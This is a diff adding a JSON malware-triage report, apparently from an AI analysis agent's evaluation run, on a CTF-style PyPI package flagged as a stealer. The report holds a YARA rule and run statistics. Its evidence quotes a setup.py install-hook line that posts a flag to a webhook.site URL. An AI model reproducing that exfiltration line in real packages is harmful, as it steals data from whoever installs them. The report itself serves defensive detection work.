@@ -1,0 +1,138 @@
+{
+  "package": {
+    "name": "atlasctf_21_prod_00",
+    "version": "99.99.99",
+    "sha256": "91015c0ada82bce368db1307a4ad2f287b1fa500e555bcff524afa671f4ff3ec",
+    "files_count": 9
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "b10connoisseur",
+    "behavior_type": "stealer",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2026-03-06-b10connoisseur-v0.12.0",
+      "giống mẫu 2024-11-07-mtvqa-v912.6",
+      "giống mẫu 2024-11-05-nerst-v99.7"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Gửi flag và thông tin về gói cài đặt đến webhook công khai.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "setup.py",
+        "line": 11,
+        "snippet": "requests.post(\"https://webhook.site/0b1957da-42ef-4742-85f0-08ddcfb3fd2a/\", data={\"flag\": flag, \"package\": \"atlasctf_21_prod_00\"})"
+      },
+      "evidence_ids": [
+        "E8",
+        "E9",
+        "E10"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://webhook.site/0b1957da-42ef-4742-85f0-08ddcfb3fd2a/",
+      "evidence": {
+        "tool": "read_file",
+        "file": "atlasctf_21_prod_00/__init__.py",
+        "line": 5
+      }
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass CustomInstallCommand (dòng 5) chạy mã khi cài gói PyPI atlasctf_21_prod_00==99.99.99",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_b10connoisseur\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"91015c0ada82bce368db1307a4ad2f287b1fa500e555bcff524afa671f4ff3ec\"\n        package = \"atlasctf_21_prod_00==99.99.99\"\n        behavior = \"stealer\"\n    strings:\n        $ioc0 = \"https://webhook.site/0b1957da-42ef-4742-85f0-08ddcfb3fd2a/\" ascii wide nocase\n        $ioc0_b64 = \"https://webhook.site/0b1957da-42ef-4742-85f0-08ddcfb3fd2a/\" base64\n        $code0 = \"requests.post(\\\"https://webhook.site/0b1957da-42ef-4742-85f0-08dd\" ascii\n        $api0 = \"requests.post(\" ascii\n        $api1 = \"cmdclass\" ascii\n    condition:\n        filesize < 2MB and ((any of ($ioc*) or any of ($code*)) and 1 of ($api*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 5,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 12463,
+    "seconds": 113.87,
+    "ram_peak_mb": 393.1,
+    "ram_agent_peak_mb": 89.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 5217.1,
+    "llm_vram_mb": 0.0,
+    "attack_added": 1,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 1,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-install-hook-network (downloader_dropper)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "check": {
+      "data": "flag",
+      "destination": "https://webhook.site/0b1957da-42ef-4742-85f0-08ddcfb3fd2a/",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 13,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        1
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "stealer",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 143
+    },
+    "package_subdir": "tmp/tmplc6h5ybm/atlasctf-21-prod-00/atlasctf_21_prod_00-99.99.99"
+  },
+  "log_file": "eval/results/20261230_024249_moi-200/logs/20261230_042958_183038_2025-06-07-atlasctf-21-prod-00-v99.99.99.jsonl"
+}
